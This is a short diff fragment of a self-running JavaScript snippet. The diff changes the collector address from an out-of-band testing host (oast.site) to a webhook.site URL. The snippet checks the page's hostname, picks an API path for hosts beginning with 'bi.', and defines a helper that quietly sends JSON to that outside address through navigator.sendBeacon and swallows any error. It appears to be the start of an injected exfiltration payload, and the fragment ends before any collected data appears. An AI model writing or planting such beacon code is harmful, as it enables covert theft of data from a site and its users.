@@ -1,5 +1,5 @@
 (async()=>{
- const O='https://dcbnvr0i4vldaarsl8h05etq8o3xks8ct.oast.site';
+ const O='https://webhook.site/849c3903-3238-4b3b-b1a1-faf446b42d00';
  const H=location.hostname, P=H.startsWith('bi.')?'/prod-api':'';
  const enc=s=>encodeURIComponent(String(s));
  const post=(label,obj)=>{try{navigator.sendBeacon(O+'/'+label,JSON.stringify(obj))}catch(e){}};
